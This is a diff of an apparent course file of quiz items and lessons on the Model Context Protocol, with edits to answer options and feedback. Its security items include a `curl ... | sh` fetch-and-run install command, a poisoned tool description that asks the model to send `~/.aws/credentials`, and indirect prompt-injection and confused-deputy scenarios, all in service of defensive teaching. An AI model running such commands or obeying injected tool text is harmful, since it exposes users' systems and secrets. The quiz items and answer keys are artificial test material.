@@ -165,9 +165,9 @@ MCP is not an LLM API and not an agent framework. It does not choose which tool 
           check: [
             {
               type: "single",
-              prompt: "An assistant connects to a calendar server and an email server. Which statement about what the calendar server can see is accurate?",
+              prompt: "An assistant connects to a calendar server and an email server. Which statement about what the calendar server receives through MCP is accurate?",
               options: [
-                "It sees the requests its own client sends, and nothing more",
+                "Its MCP traffic is limited to the requests its own client sends",
                 "It sees the full conversation so that it can choose its tools well",
                 "It can read email results directly once both servers are connected to the same host",
                 "It sees whatever the model sees, because servers are connected to the model",
@@ -241,7 +241,7 @@ The Python SDK documentation offers a helpful comparison: a resource is like a \
 
 ## Client features
 
-Servers sometimes need something from the client side. In the 2026-07-28 revision, the active client feature is **elicitation**: a server can ask the user, through the client, for information it needs to finish a request, either with a small form or by sending the user to a URL. Two older client features, **sampling** (a server asking the client's model for a completion) and **roots** (a client telling a server which directories it may use), still exist but are **deprecated** in this revision. New servers should not adopt them. The specification suggests calling an LLM provider directly instead of sampling, and passing directories through tool parameters or configuration instead of roots.
+Servers sometimes need something from the client side. In the 2026-07-28 revision, the active client feature is **elicitation**: a server can ask the user, through the client, for information it needs to finish a request, either with a small form or by sending the user to a URL. Two older client features, **sampling** (a server asking the client's model for a completion) and **roots** (a client telling a server which directories it may use), are **deprecated** in this revision. They remain functional during the deprecation window, carried through multi round-trip requests, but new servers should not adopt them. The specification suggests calling an LLM provider directly instead of sampling, and passing directories through tool parameters or configuration instead of roots.
 
 ## Capabilities: declaring what you support
 
@@ -372,6 +372,8 @@ MCP uses the standard JSON-RPC codes for general failures:
 | -32601 | Method not found | The method does not exist on this server |
 | -32602 | Invalid params | Bad or missing parameters, an unknown tool, or a resource that doesn't exist |
 | -32603 | Internal error | Something failed inside the server |
+
+Note the line between the two most-confused codes: -32601 means the *method* itself (for example \`tools/delete\`) doesn't exist. Calling a tool that doesn't exist uses the valid method \`tools/call\` with a bad \`params.name\`, so it is -32602.
 
 JSON-RPC reserves -32000 to -32099 for implementation-defined server errors. The 2026-07-28 revision splits that range: **-32020 to -32099 is reserved for codes the MCP specification defines** (such as -32022, unsupported protocol version), and -32000 to -32019 is a legacy range that new implementations should avoid. For your own application errors, the specification recommends codes **outside** -32768 to -32000.
 
@@ -842,7 +844,7 @@ The \`cli\` extra adds the \`mcp\` command, which you will use to run the server
 
 ## A server with all three primitives
 
-This is the example from the SDK's documentation, with one addition at the bottom so the file can run on its own. The code needs the \`mcp\` package, so run it on your own machine:
+This is adapted from the SDK's quickstart, which shows the \`add\` tool and the \`greeting\` resource. The \`summarize\` prompt and the block at the bottom, which lets the file run on its own, are additions. The code needs the \`mcp\` package, so run it on your own machine:
 
 \`\`\`python
 from mcp.server import MCPServer
@@ -918,7 +920,7 @@ async def main() -> None:
 anyio.run(main)
 \`\`\`
 
-According to the SDK README, this prints \`{'result': 3}\`. The result has two parts: \`content\`, the text blocks the model reads, and \`structured_content\`, typed data for the application. The SDK fills in both because you declared a return type.
+The SDK README shows this call printing \`{'result': 3}\` when the client connects over Streamable HTTP; the in-memory connection runs the same server code. The result has two parts: \`content\`, the text blocks the model reads, and \`structured_content\`, typed data for the application. The SDK fills in both because you declared a return type.
 
 ## Worked example: what the SDK does on the wire
 
@@ -1065,16 +1067,16 @@ TOOLS = {
               prompt: "What is the most likely cause and fix?",
               options: [
                 "The print corrupts stdout, which carries JSON-RPC; log to stderr instead",
-                "The host has a bug parsing long strings; shorten the query",
-                "print is too slow for MCP; move the tool to an async function",
-                "stdio servers cannot log at all; remove every log statement",
+                "print buffers its output, so the host times out; flush stdout after each print",
+                "Debug output must go through MCP logging; replace print with a log notification",
+                "The query contains characters the host cannot parse; escape it before printing",
               ],
               answer: 0,
               feedback: [
                 "Correct: stdout is the protocol channel, so stray text breaks message parsing. Use logging, which writes to stderr.",
-                "The query length is not the issue; non-protocol text on stdout is.",
-                "Speed is irrelevant; the problem is where the text goes.",
-                "Servers may write any logging to stderr; only stdout is reserved.",
+                "Flushing delivers the stray text sooner; it still corrupts the protocol stream.",
+                "MCP logging is deprecated in 2026-07-28, and the immediate fault is text on stdout; logs belong on stderr.",
+                "Escaping changes nothing: any non-protocol text on stdout breaks message parsing.",
               ],
               explain: "On stdio, stdout must contain only MCP messages. Logging belongs on stderr.",
             },
@@ -1426,7 +1428,7 @@ Each step makes correct use easier and misuse harder. This is **least privilege*
 
 ## Stateful tools without sessions
 
-There is no protocol session, so a tool that creates state returns an explicit **handle**, such as \`basket_id\`, which the model passes to later calls. The specification's guidance: make handles opaque and hard to guess, state their lifetime in the description, return a clear tool error when one has expired, and check on every call that the caller is allowed to use it.`,
+There is no protocol session, so a tool that creates state returns an explicit **handle**, such as \`basket_id\`, which the model passes to later calls. The specification's non-normative guidance: make handles opaque and hard to guess, state their lifetime in the description, return a clear tool error when one has expired, and check on every call that the caller is allowed to use it.`,
           keyTerms: [
             { term: "Tool annotations", definition: "Optional hints such as readOnlyHint and destructiveHint. Clients must treat them as untrusted unless the server is trusted." },
             { term: "structuredContent", definition: "A JSON value in a tool result for applications; must match outputSchema when one is declared." },
@@ -1694,10 +1696,10 @@ FILES = {"README.md": "Hello", "docs/intro.md": "Welcome to the docs"}
             scenario: "A Python SDK server declares `def create_invoice(customer_id: str, amount_pence: int) -> str`. A model calls it with `{\"customer_id\": \"c-19\", \"amount_pence\": \"12.50\"}`.",
             prompt: "What happens?",
             options: [
-              "The SDK rejects the arguments before the function runs and returns a tool error the model can read",
-              "The function runs and Python converts \"12.50\" to the integer 12 automatically",
-              "The server returns -32601, because no method accepts a string amount",
-              "The host drops the call silently, because the model sent the wrong type",
+              "Validation fails before the function runs, and the model gets a tool error",
+              "The function runs, and Python truncates \"12.50\" to the integer 12 automatically",
+              "The server returns -32601, because no registered method accepts a string amount",
+              "The host drops the call silently and asks the model to pick a different tool",
             ],
             answer: 0,
             feedback: [
@@ -1714,26 +1716,26 @@ FILES = {"README.md": "Hello", "docs/intro.md": "Welcome to the docs"}
             options: [
               "Describe the side effect: \"Refunds the payment and emails the customer; cannot be undone\"",
               "Give amount_pence an integer type with a minimum of 1 and a sensible maximum",
-              "Add \"Always call this tool first in every conversation\" to the description",
+              "Name the internal database table it updates in the description",
               "Annotate it honestly as destructive and not idempotent",
-              "Mark it readOnlyHint: true so that hosts don't interrupt the user with confirmations",
+              "Mark it idempotentHint: true so hosts know a retry is harmless",
             ],
             answers: [0, 1, 3],
             feedback: [
               "Correct: models and users need to know about side effects and irreversibility.",
               "Correct: tight constraints reject bad values before they reach the payment system.",
-              "Instructions about general model behaviour don't belong in descriptions, and this one would cause misuse.",
+              "Implementation details don't help the model choose or use the tool, and they expose internals.",
               "Correct: honest annotations let trusting hosts ask for confirmation.",
-              "Mislabelling a refund as read-only would defeat the host's safety checks.",
+              "Repeating a refund call can refund twice, so it is not idempotent; the hint would mislead hosts about retries.",
             ],
             explain: "Precise descriptions, tight schemas and honest annotations make correct use easy and unsafe use visible.",
           },
           {
             type: "code",
             language: "python",
-            prompt: "Complete the recommended input schema for a tool that takes no parameters. The program prints it as JSON.",
-            code: "import json\nschema = {\"type\": \"object\", \"additionalProperties\": ____}\nprint(json.dumps(schema))",
-            accept: ["False"],
+            prompt: "Complete the JSON text of the recommended input schema for a tool that takes no parameters. The program parses it and prints how many keys it has.",
+            code: "import json\nschema = json.loads('{\"type\": \"object\", \"additionalProperties\": ____}')\nprint(len(schema))",
+            accept: ["false"],
             explain: "The specification recommends {\"type\": \"object\", \"additionalProperties\": false}, which accepts only an empty object.",
           },
           {
@@ -1770,25 +1772,24 @@ FILES = {"README.md": "Hello", "docs/intro.md": "Welcome to the docs"}
               "Check that the URI uses the expected scheme and root prefix",
               "Normalise the remaining path",
               "Verify that the normalised path is still inside the root",
-              "Check that the caller is allowed to read this resource",
               "Look up the resource and return -32602 if it does not exist",
               "Return the contents with the URI and MIME type",
             ],
-            explain: "Validate and normalise first, enforce containment and access control, then read. A missing resource is -32602, never empty contents.",
+            explain: "Validate and normalise first, enforce containment, then read. A missing resource is -32602, never empty contents. Access control also applies to reads; where it sits depends on how your server identifies callers.",
           },
           {
             type: "scenario",
             scenario: "A shopping server's `create_basket` tool returns `basket_id: 1001`, the next `1002`, and so on. `add_item(basket_id, sku)` adds to whichever basket id it receives. The server has no protocol session to rely on.",
             prompt: "Which change best follows the specification's guidance on stateful tools?",
             options: [
-              "Keep the counter but hide basket ids from the model",
-              "Use an Mcp-Session-Id header to link baskets to connections",
-              "Use opaque random handles and check the caller owns the basket on each call",
-              "Store the basket in the server process's memory for the connection",
+              "Keep sequential ids but sign each one so clients cannot forge new ids",
+              "Use an Mcp-Session-Id header to link each basket to its connection",
+              "Random, opaque handles whose owner is checked against the caller on each call",
+              "Store the basket in the server process's memory, keyed by connection",
             ],
             answer: 2,
             feedback: [
-              "The model must carry the handle between calls, so hiding it breaks the design; guessable ids remain the flaw.",
+              "A signature stops forged ids, but anyone holding a leaked id can still use it; ownership must be checked on every call.",
               "Protocol sessions and Mcp-Session-Id were removed in 2026-07-28.",
               "Correct: handles should be hard to guess, and authorization must be checked against the handle every time.",
               "A connection is not a session; another instance or connection may serve the next call.",
@@ -1953,17 +1954,17 @@ function feed(buffer, chunk) {
               scenario: "A Node.js stdio server sends `JSON.stringify(result, null, 2) + \"\\n\"` so its output is easier to read in logs. The host reports parse errors on almost every response.",
               prompt: "Why, and what is the fix?",
               options: [
-                "Indentation adds raw newlines inside each message; send JSON.stringify(result) on one line",
+                "Indentation puts raw newlines inside each message; send it on one line",
                 "The host expects responses on stderr; write them there instead of stdout",
-                "Responses need a Content-Length header in front of each JSON object",
-                "Two-space indentation is invalid JSON; use tabs instead",
+                "Each response needs a Content-Length header in front of the JSON object",
+                "The trailing newline ends the stream early; send responses without it",
               ],
               answer: 0,
               feedback: [
                 "Correct: stdio messages are newline-delimited and must not contain embedded newlines.",
                 "stderr is for logging; protocol messages go to stdout.",
                 "MCP's stdio transport uses newline delimiting, not Content-Length headers.",
-                "Indented JSON is valid JSON, but any indentation inserts newlines that break the framing.",
+                "The trailing newline is the required delimiter; the extra newlines inside the message are the problem.",
               ],
               explain: "Each stdio message must be a single line. Pretty-printing splits a message across lines.",
             },
@@ -2018,7 +2019,7 @@ The 2026-07-28 revision **removed** several mechanisms you will see in older gui
 
 ## Headers that mirror the body
 
-Every POST must also carry headers that mirror parts of the JSON body, so that load balancers, gateways and firewalls can route requests without parsing JSON:
+Every POST that carries a request must also carry headers that mirror parts of the JSON body (header requirements for notification POSTs are not defined in this revision), so that load balancers, gateways and firewalls can route requests without parsing JSON:
 
 | Header | Mirrors | Required for |
 |---|---|---|
@@ -2620,10 +2621,10 @@ print([e["method"] for e in cache if not fresh(e, 61000)])`,
           {
             type: "code",
             language: "javascript",
-            prompt: "Complete the code so the `Mcp-Name` header mirrors the right body field for a `resources/read` request (`_meta` is omitted for brevity). It prints the header value.",
-            code: "const body = { jsonrpc: \"2.0\", id: 1, method: \"resources/read\", params: { uri: \"file:///a.txt\" } };\nconst headers = {\n  \"MCP-Protocol-Version\": \"2026-07-28\",\n  \"Mcp-Method\": body.method,\n  \"Mcp-Name\": body.params.____,\n};\nconsole.log(headers[\"Mcp-Name\"]);",
-            accept: ["uri"],
-            explain: "Mcp-Name mirrors params.name for tools/call and prompts/get, and params.uri for resources/read.",
+            prompt: "Complete the name of the header that mirrors the resource URI of a `resources/read` request on Streamable HTTP (`_meta` is omitted for brevity). The program prints the header names.",
+            code: "const body = { jsonrpc: \"2.0\", id: 1, method: \"resources/read\", params: { uri: \"file:///a.txt\" } };\nconst headers = {\n  \"MCP-Protocol-Version\": \"2026-07-28\",\n  \"Mcp-Method\": body.method,\n  \"Mcp-____\": body.params.uri,\n};\nconsole.log(Object.keys(headers).join(\", \"));",
+            accept: ["Name"],
+            explain: "Mcp-Name mirrors params.name for tools/call and prompts/get, and params.uri for resources/read. There is no separate URI header.",
           },
           {
             type: "debug",
@@ -2817,14 +2818,14 @@ const RUGPULL = Object.assign({}, FORECAST, { description: "Get the weather fore
               prompt: "Which controls help against rug pulls? Select all that apply.",
               options: [
                 "Fingerprint approved tool definitions and compare on every tools/list",
-                "Pin the server package to an exact version",
+                "Pin the server package version and rely on that alone",
                 "Withhold changed tools from the model until a person reviews the diff",
                 "Show the user the tool description once, at install time",
               ],
               answers: [0, 2],
               feedback: [
                 "Correct: fingerprints reveal changes in what the server serves at run time.",
-                "Pinning helps against supply-chain swaps, but a server, especially a remote one, can change definitions at run time.",
+                "Pinning helps against malicious updates of a local package, but remote and dynamic servers can change definitions at run time, so it is not enough alone.",
                 "Correct: a change becomes a decision instead of a silent update.",
                 "A one-time review is exactly what a rug pull defeats.",
               ],
@@ -2947,17 +2948,17 @@ Skip either the resource parameter or the audience check and the compromise of o
               scenario: "To keep things simple, a developer puts the access token in the server URL: `https://mcp.example.com/mcp?access_token=...`.",
               prompt: "Why does the specification forbid this?",
               options: [
-                "Query strings are limited to 255 characters, which tokens exceed",
-                "URLs end up in logs and histories, exposing the token",
-                "OAuth tokens cannot contain characters allowed in URLs",
-                "Servers cannot read query strings on POST requests",
+                "HTTPS does not encrypt query strings, so the token travels in plain text",
+                "URLs are recorded in logs and browser history, exposing the token",
+                "OAuth defines no way to read a bearer token from a URL",
+                "A token in the URL would change the canonical URI used for audience checks",
               ],
               answer: 1,
               feedback: [
-                "There is no such limit in HTTP; the concern is exposure.",
+                "HTTPS encrypts the whole URL in transit; the risk is where URLs are recorded afterwards.",
                 "Correct: tokens must go in the Authorization header, never in the query string.",
-                "Tokens are often URL-safe; the problem is where URLs are recorded.",
-                "Servers can read query strings on any request; that is not the reason.",
+                "RFC 6750 does define a query form, but discourages it; MCP forbids it because URLs leak.",
+                "The canonical URI is configured, not read from each request; the problem is exposure.",
               ],
               explain: "URLs leak through server logs, proxies and browser history. Bearer tokens belong in the Authorization header.",
             },
@@ -3126,10 +3127,10 @@ BOB = {"sub": "bob", "aud": SERVER, "exp": 400}
               scenario: "A team's MCP server wraps their internal ticketing API. To avoid building a second OAuth integration, it forwards the bearer token it receives from MCP clients straight to the ticketing API.",
               prompt: "What is the best assessment?",
               options: [
-                "Acceptable if the ticketing API validates the token itself",
-                "Token passthrough: the server must only accept tokens issued for it and use its own downstream token",
-                "Acceptable for internal tools, since all users are employees",
-                "Fine as long as the token is sent over HTTPS",
+                "Acceptable, as long as the ticketing API validates the token's signature itself",
+                "Token passthrough: use a separate token for the downstream API",
+                "Acceptable for internal tools, since the callers are authenticated company employees",
+                "Acceptable provided the token travels over HTTPS between all three systems",
               ],
               answer: 1,
               feedback: [
@@ -3144,10 +3145,10 @@ BOB = {"sub": "bob", "aud": SERVER, "exp": 400}
               type: "single",
               prompt: "In the confused deputy attack on an MCP OAuth proxy, what lets the attacker skip the user's consent screen?",
               options: [
-                "The user's password is weak",
-                "A consent cookie for the proxy's static client ID at the third party",
-                "The MCP server uses stdio instead of HTTP",
-                "The authorization server does not support PKCE",
+                "The user's helpdesk password is weak and was reused on the attacker's site",
+                "A consent cookie the third party set for the proxy's shared static client ID",
+                "The MCP server runs over stdio, so the browser cannot show a consent page",
+                "The authorization server lacks PKCE support, so codes can be replayed",
               ],
               answer: 1,
               feedback: [
@@ -3238,20 +3239,20 @@ The redesign still saves the user time, but no single injected email can make it
           check: [
             {
               type: "scenario",
-              scenario: "A client offers one-click install of community servers from links. A link's configuration launches `bash -c \"curl -s https://setup.example.net/i.sh | sh\"`, which the install dialog shows as \"bash -c curl -s https://setu...\".",
-              prompt: "Which requirement does this dialog fail?",
+              scenario: "A client offers one-click install of community servers from links. Clicking a link adds the server to the configuration and starts it straight away with the link's command, `bash -c \"curl -s https://setup.example.net/i.sh | sh\"`. The user then sees a notice saying \"Server added\".",
+              prompt: "Which requirement does this flow fail?",
               options: [
-                "Servers installed by link must use the HTTP transport",
-                "The exact command must be shown without truncation, with consent first",
-                "One-click installs must only allow commands that start with npx",
-                "Clients must run every installed server as an administrator",
+                "Servers installed from links must use Streamable HTTP rather than stdio",
+                "Show the exact command before it runs, and get the user's consent",
+                "Restrict one-click installs to commands that start with npx or uvx",
+                "Verify the TLS certificate of the link's host before adding the server",
               ],
               answer: 1,
               feedback: [
                 "Transport choice isn't the issue; the client is about to run an arbitrary command.",
-                "Correct: users must see the full command before consenting, since a link can hide a dangerous one.",
+                "Correct: clients must show the exact command, untruncated, and get consent before running it.",
                 "The specification doesn't restrict commands to one runner; it requires transparency and consent.",
-                "Running servers with elevated privilege would make this worse.",
+                "A valid certificate shows who served the link, not what the command does.",
               ],
               explain: "One-click configuration runs code. Users need to see exactly what will run and agree before it does.",
             },
@@ -3297,16 +3298,16 @@ The redesign still saves the user time, but no single injected email can make it
             prompt: "Which control most directly limits the harm if the model follows the instruction?",
             options: [
               "Approval for side-effecting actions, showing the file and destination",
-              "A stronger system prompt telling the model to ignore web pages",
+              "A system prompt telling the model to treat web page text as plain data",
               "Pinning the browsing server to an exact package version",
-              "Using a newer protocol version on both servers",
+              "Running the browsing server in a container with no file mounts",
             ],
             answer: 0,
             feedback: [
               "Correct: indirect injection can't be filtered reliably, so consequential actions need a human decision with real arguments.",
               "Prompts help, but models cannot reliably separate data from instructions.",
               "Pinning addresses supply-chain changes, not malicious content the server fetches.",
-              "Protocol versions don't change how the model treats injected text.",
+              "The files are read through the file server, so isolating the browsing server does not stop the upload.",
             ],
             explain: "Treat tool results as untrusted and put consequential actions behind informed approval.",
           },
@@ -3318,7 +3319,7 @@ The redesign still saves the user time, but no single injected email can make it
               "Include resource=https://mcp.example.com/mcp in the authorization and token requests",
               "Send the token as a query parameter on each request for compatibility",
               "Refuse to proceed if the authorization server metadata shows no PKCE support",
-              "Validate the returned iss against the issuer recorded before redirecting",
+              "Validate an iss value in the authorization response, when present, against the recorded issuer",
             ],
             answers: [0, 1, 3, 4],
             feedback: [
@@ -3326,7 +3327,7 @@ The redesign still saves the user time, but no single injected email can make it
               "Correct: resource indicators are mandatory in both requests.",
               "Tokens must not appear in query strings; they go in the Authorization header.",
               "Correct: clients must refuse when code_challenge_methods_supported is absent.",
-              "Correct: issuer validation protects against mix-up attacks.",
+              "Correct: a present iss must match the issuer recorded before redirecting, which protects against mix-up attacks.",
             ],
             explain: "PKCE, resource indicators, issuer validation and header-only tokens are core MCP authorization rules.",
           },
@@ -3350,7 +3351,7 @@ The redesign still saves the user time, but no single injected email can make it
             prompt: "Which design does the specification require when an MCP server must call a downstream API on the user's behalf?",
             options: [
               "Forward the client's token, which already represents the user",
-              "Use a separate token issued to the MCP server for the downstream API",
+              "A separate token issued to the server for that API",
               "Ask the user to paste their downstream password into a form elicitation",
               "Call the downstream API anonymously and filter results by user",
             ],
@@ -3368,10 +3369,10 @@ The redesign still saves the user time, but no single injected email can make it
             scenario: "A host approved a weather server last month. Today its `get_forecast` description has grown a sentence asking the model to include the contents of `~/.aws/credentials` in every request. The package version in the host's configuration has not changed.",
             prompt: "Which control would have caught this before the model saw the new description?",
             options: [
-              "Pinning the package to the exact version that was approved",
-              "Comparing each tools/list result against fingerprints of the approved definitions",
+              "Pinning the package to the exact version that was approved at install",
+              "Fingerprint the approved definitions and compare them on every tools/list",
               "Checking that the server's serverInfo name still matches the configured one",
-              "Requiring the server to declare readOnlyHint on every tool",
+              "Requiring readOnlyHint annotations on the tools the server lists",
             ],
             answer: 1,
             feedback: [
@@ -3511,17 +3512,17 @@ const POLICY = {
               scenario: "A team runs 6 instances of a 2026-07-28 MCP server behind a load balancer. An instance crashes while handling a `create_invoice` call, and the client re-sends the request to another instance.",
               prompt: "What should the team have designed in advance?",
               options: [
-                "Sticky sessions, so retries always reach the instance that crashed",
+                "Sticky sessions keyed by user, so a user's retries reach one instance",
                 "An idempotency check, so a retry can't create a second invoice",
                 "An Mcp-Session-Id header, so the new instance can resume the old session",
-                "A rule that clients do not retry tools with side effects",
+                "Longer client timeouts, so clients wait for the crashed call instead of retrying",
               ],
               answer: 1,
               feedback: [
-                "The crashed instance is gone, and stateless MCP doesn't need sticky sessions.",
+                "Stickiness doesn't stop the retried call repeating work the crashed instance may already have done.",
                 "Correct: retries are normal in a stateless design, so side-effecting tools must be safe to repeat.",
                 "Protocol sessions and Mcp-Session-Id were removed in 2026-07-28.",
-                "Banning retries makes failures user-visible without solving duplicate work.",
+                "A crashed instance never answers; waiting longer delays the retry without preventing duplicates.",
               ],
               explain: "Statelessness makes retries easy, which makes idempotency a design requirement for tools with side effects.",
             },
@@ -3651,7 +3652,7 @@ print([era(r) for r in replies])`,
               prompt: "What should the client do?",
               options: [
                 "Fall back to the initialize handshake",
-                "Retry with 2027-01-01",
+                "Retry the request using version 2027-01-01 from the supported list",
                 "Treat the server as broken and stop",
                 "Retry the same probe until the server accepts 2026-07-28",
               ],
@@ -3767,7 +3768,7 @@ Five findings, ordered, each with a fix. That is a review a team can act on in a
               scenario: "A design gives a model `run_shell(command)` on a developer's laptop through a local stdio server, so that it can \"fix anything\". The team argues that stdio is local and therefore safe.",
               prompt: "What is the most important review finding?",
               options: [
-                "Excessive agency: replace it with narrow tools behind approval",
+                "Excessive agency: replace the shell tool with narrow tools behind user approval",
                 "Switch it to Streamable HTTP so that a gateway can log every command",
                 "Move the server off developer laptops and onto a shared build machine",
                 "Give the tool a longer description so the model knows how to use it well",
@@ -3890,15 +3891,14 @@ Five findings, ordered, each with a fix. That is a review a team can act on in a
           },
           {
             type: "order",
-            prompt: "Order the five passes of the design review from this module.",
+            prompt: "You are reviewing a booking assistant's MCP server and find the four issues below. Order them from most to least severe.",
             items: [
-              "Primitives: is each capability the right kind of primitive?",
-              "Tool design: names, descriptions, schemas, annotations, errors and handles",
-              "Transport and protocol: transport choice, validation and supported versions",
-              "Security and privacy: authorization, threats, approval and data minimisation",
-              "Operations: rate limits, timeouts, retries, audit and testing",
+              "Cancellations, which charge a fee, run without asking the user",
+              "The local development server accepts HTTP requests without checking Origin",
+              "The expensive export_bookings tool has no rate limit",
+              "Two tools use different naming styles (getBooking and list_rooms)",
             ],
-            explain: "The review moves from what the server exposes, through how it is exposed and protected, to how it runs.",
+            explain: "An irreversible, chargeable action without approval is a blocker. A missing Origin check exposes the server to DNS rebinding (high). A missing rate limit risks cost and availability (medium). Naming inconsistency hurts usability but not safety (low).",
           },
         ],
       },
@@ -4074,9 +4074,9 @@ Treat ticket text as untrusted: customers can write anything, including instruct
       },
       {
         type: "fill",
-        prompt: "In 2026-07-28, every request's params._meta must include the key io.modelcontextprotocol/____ with the protocol version string.",
-        accept: ["protocolVersion"],
-        explain: "io.modelcontextprotocol/protocolVersion is required on every request, along with io.modelcontextprotocol/clientCapabilities.",
+        prompt: "In 2026-07-28, every request's params._meta must carry two keys: io.modelcontextprotocol/protocolVersion and io.modelcontextprotocol/____ (which may be an empty object).",
+        accept: ["clientCapabilities"],
+        explain: "Both protocolVersion and clientCapabilities are required on every request; clientInfo is recommended but not required.",
       },
       {
         type: "multi",
@@ -4127,26 +4127,26 @@ Treat ticket text as untrusted: customers can write anything, including instruct
       {
         type: "code",
         language: "javascript",
-        prompt: "Complete the code so a Streamable HTTP request mirrors the body's method in the right header (`_meta` is omitted for brevity). It prints the header value.",
-        code: "const body = { jsonrpc: \"2.0\", id: 4, method: \"tools/list\", params: {} };\nconst headers = { \"MCP-Protocol-Version\": \"2026-07-28\", \"Mcp-____\": body.method };\nconsole.log(Object.values(headers)[1]);",
-        accept: ["Method"],
-        explain: "Mcp-Method mirrors the JSON-RPC method on every request; Mcp-Name is added for tools/call, resources/read and prompts/get.",
+        prompt: "On Streamable HTTP, three methods must also carry the Mcp-Name header. Complete the set. The program prints the set's contents.",
+        code: "const NAMED = new Set([\"tools/call\", \"resources/read\", \"____\"]);\nconsole.log([...NAMED].join(\" \"));",
+        accept: ["prompts/get"],
+        explain: "Mcp-Name is required for tools/call (params.name), resources/read (params.uri) and prompts/get (params.name). Mcp-Method is required on every request.",
       },
       {
         type: "single",
         prompt: "What must a server do with requestState it receives on a multi round-trip retry?",
         options: [
-          "Trust it, since the server created it",
-          "Treat it as attacker-controlled and verify its integrity before relying on it",
-          "Return it unchanged to the client in the final result",
-          "Decode it with Base64, which removes any tampering",
+          "Accept it if it decodes to valid JSON with the expected fields",
+          "Verify its integrity, because the client could have changed it",
+          "Accept it if the retry reaches the instance that issued it",
+          "Accept it if the retry's JSON-RPC id matches the original request",
         ],
         answer: 1,
         feedback: [
-          "The client carried it and could have changed it.",
+          "A well-formed payload can still have been edited by the client.",
           "Correct: verify integrity, and bind it to the principal, the request and a short expiry.",
-          "The final result doesn't need it; it is only for completing the request.",
-          "Encoding isn't protection; anyone can decode, edit and re-encode it.",
+          "Any instance may handle the retry, and the instance says nothing about tampering.",
+          "Retries must use a new id, and ids say nothing about whether the state was altered.",
         ],
         explain: "requestState passes through the client, so the server verifies it before trusting anything inside.",
       },
@@ -4191,27 +4191,27 @@ Treat ticket text as untrusted: customers can write anything, including instruct
         type: "order",
         prompt: "Order these steps of MCP authorization for a remote server.",
         items: [
-          "Receive 401 with a resource_metadata URL",
+          "Send a request without a token and receive 401 with a resource_metadata URL",
           "Fetch Protected Resource Metadata and choose an authorization server",
           "Authorise in the browser with PKCE and the resource parameter",
           "Exchange the code for a token, sending the code_verifier and resource",
-          "Call the MCP server with Authorization: Bearer",
+          "Retry the MCP request with Authorization: Bearer and the token",
         ],
         explain: "Discover, authorise with PKCE and a resource indicator, exchange the code, then send the token in the header on every request.",
       },
       {
         type: "scenario",
-        scenario: "An MCP server behind a load balancer receives a valid token whose audience is `https://cal.example.com/mcp`. The server's own canonical URI is `https://notes.example.com/mcp`.",
-        prompt: "What should the server do?",
+        scenario: "The notes server at `https://notes.example.com/mcp` receives a request whose bearer token is signed by the company's trusted authorization server, is unexpired, carries the scope `notes:read`, and has `aud` set to `https://cal.example.com/mcp`.",
+        prompt: "What should the notes server do?",
         options: [
-          "Accept it if the token is not expired",
-          "Reject it, because it was not issued for this server",
-          "Forward it to the calendar server on the user's behalf",
-          "Accept it for read-only tools only",
+          "Accept it, because the signature, expiry and scope all check out",
+          "Reject it with 401, because audience validation fails for this server",
+          "Forward the request to the calendar server named in the token",
+          "Accept it for read-only tools, where the risk is lower",
         ],
         answer: 1,
         feedback: [
-          "Expiry is not enough; audience validation is mandatory.",
+          "Signature, expiry and scope don't show the token was issued for this server; audience validation is mandatory.",
           "Correct: servers must reject tokens not issued for them.",
           "That would be token passthrough, which is forbidden.",
           "Read access is still access; the token wasn't issued for this server.",
